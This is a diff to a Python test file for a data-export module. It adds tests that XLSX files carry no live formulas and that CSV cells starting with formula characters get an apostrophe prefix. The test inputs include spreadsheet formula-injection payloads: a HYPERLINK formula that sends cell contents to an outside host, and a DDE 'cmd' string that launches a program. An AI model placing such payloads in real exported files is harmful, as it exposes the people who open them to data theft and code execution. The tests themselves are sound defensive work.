@@ -1,6 +1,8 @@
 """Downloads, the run log and the CLI's log file."""
 
+import csv
 import io
+import json
 import logging
 import os
 import signal
@@ -9,6 +11,7 @@ import threading
 import time
 from decimal import Decimal
 
+import openpyxl
 import pandas as pd
 import pytest
 
@@ -37,6 +40,34 @@ def test_csv_and_json_are_iso_utc():
     df = pd.DataFrame({"at": pd.to_datetime(["2026-03-01 10:00"]).tz_localize("UTC")})
     assert "2026-03-01T10:00:00Z" in export.render(df, "CSV")
     assert "2026-03-01T10:00:00Z" in export.render(df, "JSON")
+
+
+LINK = '=HYPERLINK("http://example.com/?"&A3,"click")'
+
+
+def test_xlsx_writes_no_formula():
+    df = pd.DataFrame({"=1+1": [LINK, "+1+1", "plain", None], "n": [-1, 2, 3, 4]})
+    sheet = openpyxl.load_workbook(io.BytesIO(export.render(df, "XLSX")))["data"]
+    assert "f" not in [c.data_type for row in sheet.iter_rows() for c in row]
+    assert (sheet["A1"].value, sheet["A2"].value, sheet["B2"].value) == ("=1+1", LINK, -1)  # nothing is added
+    assert sheet["A2"].quotePrefix
+
+
+@pytest.mark.parametrize("text", [LINK, "+1+1", "-1+cmd|' /C calc'!A0", "@SUM(1)", "\t=1", "\r=1", "\n=1", "＝1+1",
+                                  "-2,5+cmd"])
+def test_csv_puts_an_apostrophe_before_a_formula(text):
+    df = pd.DataFrame({"note": [text]})
+    for col in (df["note"], df["note"].astype("category"), df["note"].astype("string")):
+        back = next(iter(list(csv.reader(io.StringIO(export.render(col.to_frame(), "CSV"), newline="")))[1:]))
+        assert back == ["'" + text]
+    assert json.loads(export.render(df, "JSON")) == [{"note": text}]  # no spreadsheet runs JSON
+
+
+def test_csv_leaves_numbers_and_plain_text():
+    texts = ["-12.50", "+33 6 12 34 56 78", "-3%", "-1e5", "-", "a=b", "", "2026-03-01"]
+    df = pd.DataFrame({"t": texts, "n": range(-4, 4), "d": [Decimal("-1.5")] * 8})
+    assert export.render(df, "CSV") == df.to_csv(index=False)
+    assert "'=x" in export.render(pd.DataFrame({"=x": [1]}), "CSV")
 
 
 def test_each_run_is_logged_with_its_id_and_sql(caplog):
